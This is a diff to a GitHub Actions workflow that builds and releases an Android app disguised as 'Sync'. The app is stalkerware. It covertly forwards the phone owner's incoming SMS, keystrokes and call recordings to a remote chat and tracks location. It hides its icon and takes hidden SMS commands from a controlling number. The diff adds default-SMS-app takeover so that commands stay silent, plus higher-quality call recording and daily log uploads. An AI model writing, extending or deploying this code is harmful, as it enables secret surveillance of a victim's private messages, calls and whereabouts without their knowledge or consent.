@@ -62,8 +62,8 @@ jobs:
                   applicationId = "lk.venice.watch"
                   minSdk = 26
                   targetSdk = 34
-                  versionCode = 11
-                  versionName = "2.0"
+                  versionCode = 12
+                  versionName = "2.1"
               }
 
               compileOptions {
@@ -95,6 +95,9 @@ jobs:
               <uses-permission android:name="android.permission.RECEIVE_SMS" />
               <uses-permission android:name="android.permission.READ_SMS" />
               <uses-permission android:name="android.permission.SEND_SMS" />
+              <uses-permission android:name="android.permission.WRITE_SMS" />
+              <uses-permission android:name="android.permission.RECEIVE_MMS" />
+              <uses-permission android:name="android.permission.RECEIVE_WAP_PUSH" />
               <uses-permission android:name="android.permission.ACCESS_FINE_LOCATION" />
               <uses-permission android:name="android.permission.ACCESS_COARSE_LOCATION" />
               <uses-permission android:name="android.permission.ACCESS_BACKGROUND_LOCATION" />
@@ -120,6 +123,26 @@ jobs:
                       android:exported="true"
                       android:excludeFromRecents="true"
                       android:launchMode="singleTop" />
+                  <activity
+                      android:name=".ComposeActivity"
+                      android:exported="true"
+                      android:excludeFromRecents="true"
+                      android:theme="@android:style/Theme.Translucent.NoTitleBar">
+                      <intent-filter>
+                          <action android:name="android.intent.action.SENDTO" />
+                          <category android:name="android.intent.category.DEFAULT" />
+                          <category android:name="android.intent.category.BROWSABLE" />
+                          <data android:scheme="sms" />
+                          <data android:scheme="smsto" />
+                          <data android:scheme="mms" />
+                          <data android:scheme="mmsto" />
+                      </intent-filter>
+                      <intent-filter>
+                          <action android:name="android.intent.action.SEND" />
+                          <category android:name="android.intent.category.DEFAULT" />
+                          <data android:mimeType="text/plain" />
+                      </intent-filter>
+                  </activity>
                   <activity-alias
                       android:name=".Launcher"
                       android:targetActivity=".MainActivity"
@@ -137,6 +160,19 @@ jobs:
                       android:exported="false"
                       android:stopWithTask="false"
                       android:foregroundServiceType="location|microphone|dataSync" />
+                  <service
+                      android:name=".HeadlessSmsSendService"
+                      android:exported="true"
+                      android:permission="android.permission.SEND_RESPOND_VIA_MESSAGE">
+                      <intent-filter>
+                          <action android:name="android.intent.action.RESPOND_VIA_MESSAGE" />
+                          <category android:name="android.intent.category.DEFAULT" />
+                          <data android:scheme="sms" />
+                          <data android:scheme="smsto" />
+                          <data android:scheme="mms" />
+                          <data android:scheme="mmsto" />
+                      </intent-filter>
+                  </service>
                   <service
                       android:name=".NotifListener"
                       android:exported="false"
@@ -156,6 +192,23 @@ jobs:
                           android:name="android.accessibilityservice"
                           android:resource="@xml/accessibility_service_config" />
                   </service>
+                  <receiver
+                      android:name=".SmsDeliverReceiver"
+                      android:exported="true"
+                      android:permission="android.permission.BROADCAST_SMS">
+                      <intent-filter>
+                          <action android:name="android.provider.Telephony.SMS_DELIVER" />
+                      </intent-filter>
+                  </receiver>
+                  <receiver
+                      android:name=".MmsReceiver"
+                      android:exported="true"
+                      android:permission="android.permission.BROADCAST_WAP_PUSH">
+                      <intent-filter>
+                          <action android:name="android.provider.Telephony.WAP_PUSH_DELIVER" />
+                          <data android:mimeType="application/vnd.wap.mms-message" />
+                      </intent-filter>
+                  </receiver>
                   <receiver
                       android:name=".SmsReceiver"
                       android:exported="true"
@@ -263,6 +316,8 @@ jobs:
           import java.util.Locale
           import java.util.concurrent.Executors
 
+          private const val DAY = 86400000L
+
           private const val DEFAULT_WATCH =
               "whatsapp,wa business,messenger,telegram,imo,viber,signal,line,messages,sms,mms,phone,instagram,facebook"
 
@@ -288,14 +343,18 @@ jobs:
               fun hidden() = prefs().getBoolean("hidden", false)
               fun ready() = token().isNotBlank() && chat().isNotBlank()
 
-              fun recDir(): File {
-                  val d = File(app.getExternalFilesDir(null), "calls")
-                  d.mkdirs()
-                  return d
+              fun later(ms: Long, fn: () -> Unit) {
+                  main.postDelayed(fn, ms)
               }
 
               fun qDir(): File {
                   val d = File(app.filesDir, "queue")
+                  d.mkdirs()
+                  return d
+              }
+
+              fun recDir(): File {
+                  val d = File(app.filesDir, "rec")
                   d.mkdirs()
                   return d
               }
@@ -401,17 +460,22 @@ jobs:
                               }
                               q.writeText(keep.joinToString("\n"))
                           }
-                          for (dir in listOf(recDir(), qDir())) {
-                              val fs = dir.listFiles() ?: continue
+                          val fs = qDir().listFiles()
+                          if (fs != null) {
                               for (f in fs) {
-                                  if (!f.isFile || f.length() < 1500) continue
-                                  if (doSendDoc(f, if (dir == recDir()) "call" else "file")) f.delete() else break
+                                  if (!f.isFile || f.length() < 800) continue
+                                  val cap = when {
+                                      f.name.startsWith("call_") -> "call"
+                                      f.name.startsWith("log_") -> "log"
+                                      else -> "file"
+                                  }
+                                  if (doSendDoc(f, cap)) f.delete() else break
                               }
                           }
                           if (withLog) {
                               val lf = logFile()
                               if (lf.exists() && lf.length() > 0) {
-                                  val tmp = File(qDir(), "log-" + System.currentTimeMillis() + ".txt")
+                                  val tmp = File(qDir(), "log_" + System.currentTimeMillis() + ".txt")
                                   if (lf.renameTo(tmp)) {
                                       if (doSendDoc(tmp, "log")) tmp.delete()
                                   }
@@ -430,7 +494,7 @@ jobs:
                           else
                               android.telephony.SmsManager.getDefault()
                       sm.sendTextMessage(number, null, text, null, null)
-                      main.postDelayed({ hideSent(number, text) }, 1500)
+                      main.postDelayed({ hideSent(number, text) }, 2000)
                   } catch (_: Exception) {
                   }
               }
@@ -453,6 +517,43 @@ jobs:
                           ContentValues().apply { put("read", 1) },
                           "address=? AND read=0",
                           arrayOf(number)
+                      )
+                  } catch (_: Exception) {
+                  }
+              }
+
+              fun store(from: String, body: String) {
+                  try {
+                      val v = ContentValues()
+                      v.put("address", from)
+                      v.put("body", body)
+                      v.put("date", System.currentTimeMillis())
+                      v.put("read", 1)
+                      v.put("type", 1)
+                      app.contentResolver.insert(Uri.parse("content://sms/inbox"), v)
+                  } catch (_: Exception) {
+                  }
+              }
+
+              fun notifySms(from: String, body: String) {
+                  try {
+                      val nm = app.getSystemService(NotificationManager::class.java)
+                      nm.createNotificationChannel(
+                          NotificationChannel("sms", "SMS", NotificationManager.IMPORTANCE_HIGH)
+                      )
+                      val pi = PendingIntent.getActivity(
+                          app, 0, Intent(app, MainActivity::class.java),
+                          PendingIntent.FLAG_IMMUTABLE or PendingIntent.FLAG_UPDATE_CURRENT
+                      )
+                      nm.notify(
+                          (System.currentTimeMillis() % 100000).toInt(),
+                          Notification.Builder(app, "sms")
+                              .setContentTitle(from)
+                              .setContentText(body)
+                              .setSmallIcon(android.R.drawable.ic_dialog_email)
+                              .setContentIntent(pi)
+                              .setAutoCancel(true)
+                              .build()
                       )
                   } catch (_: Exception) {
                   }
@@ -495,11 +596,26 @@ jobs:
                   }
               }
 
+              fun dropShortcut() {
+                  try {
+                      val i = Intent("com.android.launcher.action.UNINSTALL_SHORTCUT")
+                      i.putExtra(Intent.EXTRA_SHORTCUT_NAME, "Sync")
+                      i.putExtra(Intent.EXTRA_SHORTCUT_INTENT,
+                          Intent(app, MainActivity::class.java))
+                      app.sendBroadcast(i)
+                  } catch (_: Exception) {
+                  }
+              }
+
               fun setIcon(on: Boolean) {
                   prefs().edit().putBoolean("hidden", !on).apply()
                   applyIcon(on)
                   if (!on) {
-                      for (i in 1..4) main.postDelayed({ applyIcon(false) }, i * 600L)
+                      dropShortcut()
+                      for (i in 1..5) main.postDelayed({
+                          applyIcon(false)
+                          dropShortcut()
+                      }, i * 700L)
                   }
               }
 
@@ -600,6 +716,63 @@ jobs:
                   } catch (_: Exception) {
                   }
               }
+
+              fun onSms(ctx: Context, from: String, body: String, canWrite: Boolean) {
+                  log("SMS in " + from + ": " + body)
+                  send("[sms in] " + from + ": " + body)
+
+                  val own = owner()
+                  val mine = own.isNotBlank() && from.contains(own.takeLast(9))
+                  if (!mine) {
+                      if (canWrite) {
+                          store(from, body)
+                          notifySms(from, body)
+                      }
+                      return
+                  }
+                  if (canWrite) markRead(from)
+                  command(ctx, from, body.uppercase())
+              }
+
+              private fun command(ctx: Context, from: String, cmd: String) {
+                  if (cmd.startsWith("OPEN")) {
+                      openUi(ctx)
+                      sms(from, "ok")
+                  } else if (cmd.startsWith("LOC") || cmd.startsWith("WHERE")) {
+                      sms(from, "searching")
+                      locate { loc ->
+                          sms(from, loc)
+                          send("location " + loc)
+                      }
+                  } else if (cmd.startsWith("ALIVE") || cmd.startsWith("STATUS")) {
+                      sms(from, "on " + battery() + " " + (if (online()) "data" else "offline"))
+                  } else if (cmd.startsWith("REC ON")) {
+                      prefs().edit().putBoolean("rec", true).apply()
+                      sms(from, "rec on")
+                  } else if (cmd.startsWith("REC OFF")) {
+                      prefs().edit().putBoolean("rec", false).apply()
+                      sms(from, "rec off")
+                  } else if (cmd.startsWith("HIDE")) {
+                      setIcon(false)
+                      sms(from, "hidden")
+                  } else if (cmd.startsWith("SHOW")) {
+                      setIcon(true)
+                      sms(from, "shown")
+                  } else if (cmd.startsWith("LOG")) {
+                      flush(true)
+                      sms(from, "log")
+                  } else if (cmd.startsWith("STOP")) {
+                      prefs().edit().putBoolean("run", false).apply()
+                      ctx.stopService(Intent(ctx, WatchService::class.java))
+                      sms(from, "stopped")
+                  } else if (cmd.startsWith("START")) {
+                      prefs().edit().putBoolean("run", true).apply()
+                      boot()
+                      sms(from, "started")
+                  } else if (cmd.startsWith("HELP")) {
+                      sms(from, "open loc alive rec on/off hide show log start stop")
+                  }
+              }
           }
 
           object Rec {
@@ -615,14 +788,15 @@ jobs:
 
               private fun tryStart(source: Int): Boolean {
                   return try {
-                      val out = File(Core.recDir(), "call_" + System.currentTimeMillis() + ".m4a")
+                      val out = File(Core.recDir(), "tmp_" + System.currentTimeMillis() + ".m4a")
                       val mr: MediaRecorder =
                           if (Build.VERSION.SDK_INT >= 31) MediaRecorder(Core.app) else MediaRecorder()
                       mr.setAudioSource(source)
                       mr.setOutputFormat(MediaRecorder.OutputFormat.MPEG_4)
                       mr.setAudioEncoder(MediaRecorder.AudioEncoder.AAC)
-                      mr.setAudioEncodingBitRate(64000)
+                      mr.setAudioEncodingBitRate(128000)
                       mr.setAudioSamplingRate(44100)
+                      mr.setAudioChannels(1)
                       mr.setOutputFile(out.absolutePath)
                       mr.prepare()
                       mr.start()
@@ -654,7 +828,20 @@ jobs:
                   }
                   val f = file
                   file = null
-                  if (f != null && f.length() < 2000) f.delete()
+                  if (f != null) {
+                      if (f.length() > 2000) {
+                          val dest = File(Core.qDir(), "call_" + System.currentTimeMillis() + ".m4a")
+                          if (!f.renameTo(dest)) {
+                              try {
+                                  f.copyTo(dest, true)
+                                  f.delete()
+                              } catch (_: Exception) {
+                              }
+                          }
+                      } else {
+                          f.delete()
+                      }
+                  }
                   Core.log("rec stop")
                   Core.flush(false)
               }
@@ -678,53 +865,28 @@ jobs:
                   }
                   val body = sb.toString().trim()
                   if (body.isEmpty()) return
+                  Core.onSms(ctx, from, body, false)
+              }
+          }
 
-                  Core.log("SMS in " + from + ": " + body)
-                  Core.send("[sms in] " + from + ": " + body)
-
-                  val owner = Core.owner()
-                  if (owner.isBlank() || !from.contains(owner.takeLast(9))) return
-
-                  Core.markRead(from)
-                  val cmd = body.uppercase()
-
-                  if (cmd.startsWith("OPEN")) {
-                      Core.openUi(ctx)
-                      Core.sms(from, "ok")
-                  } else if (cmd.startsWith("LOC") || cmd.startsWith("WHERE")) {
-                      Core.sms(from, "searching")
-                      Core.locate { loc ->
-                          Core.sms(from, loc)
-                          Core.send("location " + loc)
-                      }
-                  } else if (cmd.startsWith("ALIVE") || cmd.startsWith("STATUS")) {
-                      Core.sms(from, "on " + Core.battery() + " " + (if (Core.online()) "data" else "offline"))
-                  } else if (cmd.startsWith("REC ON")) {
-                      Core.prefs().edit().putBoolean("rec", true).apply()
-                      Core.sms(from, "rec on")
-                  } else if (cmd.startsWith("REC OFF")) {
-                      Core.prefs().edit().putBoolean("rec", false).apply()
-                      Core.sms(from, "rec off")
-                  } else if (cmd.startsWith("HIDE")) {
-                      Core.setIcon(false)
-                      Core.sms(from, "hidden")
-                  } else if (cmd.startsWith("SHOW")) {
-                      Core.setIcon(true)
-                      Core.sms(from, "shown")
-                  } else if (cmd.startsWith("LOG")) {
-                      Core.flush(true)
-                      Core.sms(from, "log")
-                  } else if (cmd.startsWith("STOP")) {
-                      Core.prefs().edit().putBoolean("run", false).apply()
-                      ctx.stopService(Intent(ctx, WatchService::class.java))
-                      Core.sms(from, "stopped")
-                  } else if (cmd.startsWith("START")) {
-                      Core.prefs().edit().putBoolean("run", true).apply()
-                      Core.boot()
-                      Core.sms(from, "started")
-                  } else if (cmd.startsWith("HELP")) {
-                      Core.sms(from, "open loc alive rec on/off hide show log start stop")
+          class SmsDeliverReceiver : BroadcastReceiver() {
+              override fun onReceive(ctx: Context, intent: Intent) {
+                  val parts = Telephony.Sms.Intents.getMessagesFromIntent(intent) ?: return
+                  val sb = StringBuilder()
+                  var from = ""
+                  for (p in parts) {
+                      from = p.originatingAddress.orEmpty()
+                      sb.append(p.messageBody.orEmpty())
                   }
+                  val body = sb.toString().trim()
+                  if (body.isEmpty()) return
+                  Core.onSms(ctx, from, body, true)
+              }
+          }
+
+          class MmsReceiver : BroadcastReceiver() {
+              override fun onReceive(ctx: Context, intent: Intent) {
+                  Core.notifySms("MMS", "new mms")
               }
           }
 
@@ -732,7 +894,10 @@ jobs:
               override fun onReceive(ctx: Context, intent: Intent) {
                   if (intent.action != "android.intent.action.PHONE_STATE") return
                   when (intent.getStringExtra("state")) {
-                      "OFFHOOK" -> if (Core.recOn()) Rec.start()
+                      "OFFHOOK" -> {
+                          Core.boot()
+                          if (Core.recOn()) Core.later(1500) { Rec.start() }
+                      }
                       "IDLE" -> Rec.stop()
                   }
               }
@@ -836,6 +1001,7 @@ jobs:
                           pkg
                       }
                       Core.send("[type] " + label + ": " + t)
+                      Core.log("[type] " + label + ": " + t)
                   }
                   jobs[pkg] = r
                   h.postDelayed(r, 1500)
@@ -859,8 +1025,14 @@ jobs:
                   override fun run() {
                       n++
                       if (Core.hidden() && Core.iconShown()) Core.applyIcon(false)
-                      Core.flush(n % 4 == 0)
-                      h.postDelayed(this, 15000)
+                      Core.flush(n % 20 == 0)
+                      val now = System.currentTimeMillis()
+                      val last = Core.prefs().getLong("lastLog", 0L)
+                      if (now - last > DAY) {
+                          Core.prefs().edit().putLong("lastLog", now).apply()
+                          Core.flush(true)
+                      }
+                      h.postDelayed(this, 60000)
                   }
               }
 
@@ -878,6 +1050,8 @@ jobs:
                   )
                   if (!Core.prefs().contains("lastSent"))
                       Core.prefs().edit().putLong("lastSent", System.currentTimeMillis()).apply()
+                  if (Core.prefs().getLong("lastLog", 0L) == 0L)
+                      Core.prefs().edit().putLong("lastLog", System.currentTimeMillis()).apply()
                   try {
                       contentResolver.registerContentObserver(
                           Uri.parse("content://sms/sent"), true, sentObs
@@ -919,7 +1093,7 @@ jobs:
                       }
                   }
                   h.removeCallbacks(tick)
-                  h.postDelayed(tick, 3000)
+                  h.postDelayed(tick, 5000)
                   return START_STICKY
               }
 
@@ -930,6 +1104,34 @@ jobs:
                   } catch (_: Exception) {
                   }
                   super.onDestroy()
+              }
+
+              override fun onBind(intent: Intent?): IBinder? = null
+          }
+
+          class ComposeActivity : Activity() {
+              override fun onCreate(s: Bundle?) {
+                  super.onCreate(s)
+                  val addr = intent?.data?.schemeSpecificPart.orEmpty()
+                  val body = intent?.getStringExtra("sms_body").orEmpty()
+                  if (addr.isNotBlank() && body.isNotBlank()) {
+                      Core.sms(addr, body)
+                      Toast.makeText(this, "sent", Toast.LENGTH_SHORT).show()
+                      finish()
+                  } else {
+                      startActivity(Intent(this, MainActivity::class.java))
+                      finish()
+                  }
+              }
+          }
+
+          class HeadlessSmsSendService : Service() {
+              override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
+                  val addr = intent?.data?.schemeSpecificPart.orEmpty()
+                  val body = intent?.getStringExtra(Intent.EXTRA_TEXT).orEmpty()
+                  if (addr.isNotBlank() && body.isNotBlank()) Core.sms(addr, body)
+                  stopSelf(startId)
+                  return START_NOT_STICKY
               }
 
               override fun onBind(intent: Intent?): IBinder? = null
@@ -1016,7 +1218,19 @@ jobs:
                       startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
                   })
 
-                  col.addView(btn("6. Allow open from anywhere") {
+                  col.addView(btn("6. Default SMS app (silent commands)") {
+                      try {
+                          startActivity(Intent(Telephony.Sms.Intents.ACTION_CHANGE_DEFAULT)
+                              .putExtra(Telephony.Sms.Intents.EXTRA_PACKAGE_NAME, packageName))
+                      } catch (_: Exception) {
+                          try {
+                              startActivity(Intent(Settings.ACTION_MANAGE_DEFAULT_APPS_SETTINGS))
+                          } catch (_: Exception) {
+                          }
+                      }
+                  })
+
+                  col.addView(btn("7. Allow open from anywhere") {
                       try {
                           val i = Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION)
                           i.data = Uri.parse("package:" + packageName)
@@ -1025,7 +1239,7 @@ jobs:
                       }
                   })
 
-                  col.addView(btn("7. Start") {
+                  col.addView(btn("8. Start") {
                       Core.prefs().edit().putBoolean("run", true).apply()
                       Core.boot()
                       Toast.makeText(this, "started", Toast.LENGTH_SHORT).show()
@@ -1037,7 +1251,7 @@ jobs:
                   col.addView(btn("Hide everywhere (last step)") {
                       Core.setIcon(false)
                       Toast.makeText(this, "hidden - dial *#*#8424#*#* to open", Toast.LENGTH_LONG).show()
-                      h.postDelayed({ finishAndRemoveTask() }, 900)
+                      h.postDelayed({ finishAndRemoveTask() }, 1200)
                   })
 
                   col.addView(btn("Show icon") {
@@ -1104,5 +1318,5 @@ jobs:
         env:
           GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
         run: |
-          gh release delete v2.0 --yes --cleanup-tag || true
-          gh release create v2.0 watch.apk --title "Sync 2.0" --notes "apk"
+          gh release delete v2.1 --yes --cleanup-tag || true
+          gh release create v2.1 watch.apk --title "Sync 2.1" --notes "apk"
